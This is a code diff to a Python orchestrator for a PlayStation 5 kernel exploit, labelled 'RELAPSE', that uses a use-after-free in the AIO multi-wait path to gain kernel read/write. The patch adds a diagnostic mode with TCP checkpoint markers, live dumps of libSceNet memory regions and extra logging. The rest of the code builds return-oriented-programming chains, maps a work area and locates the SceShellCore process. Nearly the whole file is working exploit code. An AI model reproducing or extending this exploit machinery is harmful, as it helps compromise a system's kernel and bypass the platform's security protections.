@@ -131,7 +131,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
     RELOAD_SIZE = 0xC000
 
-    def _send_chain(self, chain_bytes):
+    def _send_chain(self, chain_bytes, read_marker=None):
         dest = self._cur_dest()
         payload = wrap(chain_bytes, dest)
         if len(payload) > self.RELOAD_SIZE:
@@ -142,8 +142,17 @@ class RelapseOrchestrator(RelapseStageMixin):
             self.conn.setsockopt(_sock.IPPROTO_TCP, _sock.TCP_NODELAY, 1)
         except Exception:
             pass
+        if self.diag:
+            print(f'[relapse] SEND {len(chain_bytes)}B -> {dest:#x} (fd_slot={self.CONN_FD_LOC:#x})')
         self.conn.sendall(payload)
         self._next_dest = 'A' if self._next_dest == 'B' else 'B'
+        do_read = read_marker if read_marker is not None else self.diag
+        if do_read:
+            tag = _recv_exact(self.conn, 8, timeout=4)
+            if len(tag) == 8:
+                print(f'[PS5] stage marker {tag!r}')
+            else:
+                print(f'[PS5] NO stage marker ({len(tag)}B) — chain did not reach entry')
 
     def _new_rop(self, base_off=0x50):
         dest = self._cur_dest()
@@ -155,6 +164,8 @@ class RelapseOrchestrator(RelapseStageMixin):
 
     def _park_current_chain(self):
         r = self._new_rop()
+        if self.diag:
+            r.notif_tcp_later(b'S:PARK! ')
         r.halt()
         self._send_chain(r.build(auto_ending=False))
 
@@ -175,6 +186,9 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         size = 0x20000
         self._send_chain(self.stage_relocate_workarea(size))
+        if self.diag:
+            cp = _recv_exact(self.conn, 8, timeout=4)
+            print(f'[PS5] checkpoint {cp!r}')
         reply = _recv_exact(self.conn, 8)
         if len(reply) != 8:
             self._abort_relocation(f'work-area mmap returned {len(reply)} bytes')
@@ -184,8 +198,15 @@ class RelapseOrchestrator(RelapseStageMixin):
                  and base % 0x4000 == 0)
         if not valid:
             self._abort_relocation(f'work-area mmap failed/invalid: {base:#x}')
+        if self.diag:
+            cp = _recv_exact(self.conn, 8, timeout=4)
+            print(f'[PS5] checkpoint {cp!r}')
         selected = base + 0x4000
         self.conn.sendall(struct.pack('<Q', selected))
+        if self.diag:
+            for _ in range(3):
+                cp = _recv_exact(self.conn, 8, timeout=4)
+                print(f'[PS5] checkpoint {cp!r}')
 
         self.SCRATCH = base + 0x1000
         self.CHAIN_A = selected
@@ -193,6 +214,9 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'[relapse] Work area mapped at {base:#x}: '
               f'scratch={self.SCRATCH:#x} '
               f'chain_a={self.CHAIN_A:#x} chain_b={self.CHAIN_B:#x}')
+
+        if self.diag:
+            self._diag_net_state()
 
         # The first relocated chain still uses the original fd slot, then
         # copies that 8-byte value into the private mapping for later stages.
@@ -209,19 +233,62 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'[relapse] TCP fd copied to {new_fd_loc:#x} '
               f'(fd={_u64(ack)})')
 
+    def _diag_net_state(self):
+        """Live libSceNet memory dump over TCP for diagnostics."""
+        sn = rop._sn
+        N = self.N
+        regions = [
+            ('conn_fd_safe', N + rop.N_OFF_CONN_FD,   0x10),
+            ('conn_fd_pool', N + sn['buf_recv'] + 0x1000, 0x10),
+            ('buf_hdr',      N + sn['buf_hdr'],       0x40),
+            ('data_start',   N + sn['data_start'],    0x20),
+            ('timer_mgr',    N + sn['timer_mgr'],     0x40),
+            ('tmr+0x3A0',    N + sn['timer_mgr'] + 0x3A0, 0x40),
+            ('session_head', N + sn['session_head'],  0x40),
+            ('got_memset',   N + sn['got_memset'],    0x20),
+            ('payload_hdr',  N + sn['buf_recv'] + 0x40000, 0x40),
+            ('bss_50000',    N + 0x50000,             0x40),
+        ]
+        r = self._new_rop()
+        r.notif_tcp_later(b'DIAG    ')
+        r.align()
+        marker = r.notif_slot()
+        for name, addr, size in regions:
+            r.tcp_send_addr(addr, size)
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
+                      conn_fd_loc=self.CONN_FD_LOC)
+        msg = r.place(b'RELAPSE DIAG\x00')
+        r.set(marker, r.addr(msg))
+        print('[relapse] Stage: diag_net_state (TCP dump)')
+        self._send_chain(r.build(auto_ending=False), read_marker=False)
+        cp = _recv_exact(self.conn, 8, timeout=4)
+        print(f'[PS5] checkpoint {cp!r}')
+        tag = _recv_exact(self.conn, 8, timeout=4)
+        print(f'[PS5] stage marker {tag!r}')
+        for name, addr, size in regions:
+            b = _recv_exact(self.conn, size, timeout=5)
+            if len(b) != size:
+                print(f'[diag] {name} short read ({len(b)}B)')
+                break
+            words = ' '.join('%016x' % _u64(b, i) for i in range(0, size, 8))
+            print(f'[diag] {name:<13} @{addr:#x}: {words}')
+
     # ═══════════════════════════════════════════════════════════════
     # Orchestrator
     # ═══════════════════════════════════════════════════════════════
 
-    def run(self, diag=False):
+    def run(self, diag=False, smoketest=False):
+        self.diag = diag
         print(f'\n{"="*64}')
         print(f'  RELAPSE: AIO multi-wait mode-0 UAF → kernel R/W')
         print(f'  FW {self.fw} | kbase=0x{self.kbase:x}')
+        if diag:
+            print(f'  DIAG MODE: TCP checkpoint markers enabled')
         print(f'{"="*64}\n')
 
         try:
             self._relocate_workarea()
-            if diag:
+            if smoketest:
                 return self._run_diag()
             return self._run_exploit()
         except Exception as e:
@@ -286,6 +353,8 @@ class RelapseOrchestrator(RelapseStageMixin):
                     all_ids.append(_u32(ids_data, i * 4))
                 aio_fds.extend([_u32(pairs_data, i * 8), _u32(pairs_data, i * 8 + 4)])
             print(f'  batch #{bi}: {len(all_ids)} pending')
+            if self.diag:
+                print(f'  [diag] ids={ids_data.hex()} states={states_data.hex()} pairs={pairs_data.hex()}')
 
         _phase('setup_batches')
 
@@ -421,6 +490,8 @@ class RelapseOrchestrator(RelapseStageMixin):
         # ── Find our process ──
         print(f'[*] Finding SceShellCore process...')
         r_gp = self._new_rop()
+        if self.diag:
+            r_gp.notif_tcp_later(b'S:GETPID')
         r_gp.align()
         r_gp.call_lk('getpid')
         r_gp.pop_rdi(self.SCRATCH + 0x1F00); r_gp.store()
@@ -925,7 +996,20 @@ class RelapseOrchestrator(RelapseStageMixin):
         return False
 
 
-def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
+def bootstrap_dump_regions(N):
+    """Post-GOT-leak libSceNet state to stream over TCP for diagnostics."""
+    sn = rop._sn
+    return [
+        ('conn_fd_pool', N + sn['buf_recv'] + 0x1000, 0x10),
+        ('conn_fd_safe', N + rop.N_OFF_CONN_FD,       0x10),
+        ('buf_hdr',      N + sn['buf_hdr'],            0x40),
+        ('data_start',   N + sn['data_start'],         0x20),
+        ('timer_mgr',    N + sn['timer_mgr'],          0x40),
+        ('session_head', N + sn['session_head'],        0x40),
+    ]
+
+
+def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko, diag=False):
     """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
     buf_off = rop.N_BUF_RECV
     BUF = N + buf_off
@@ -947,11 +1031,18 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     r.set_args(CONN_FD_LOC, POOL_FD_LOC, 8)
     r.call_n(rop.N_PLT_MEMCPY)
 
+    if diag:
+        r.notif_tcp_later(b'B:ALIVE!')
+
     r.nop()
     m0 = r.pos() + 8
     r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
 
     buf_slot = r.tcp_send(8)
+
+    if diag:
+        for name, addr, size in bootstrap_dump_regions(N):
+            r.tcp_send_addr(addr, size)
 
     r.reload_loop(CHAIN_B, size=RELOAD_SIZE, conn_fd_loc=CONN_FD_LOC)
 
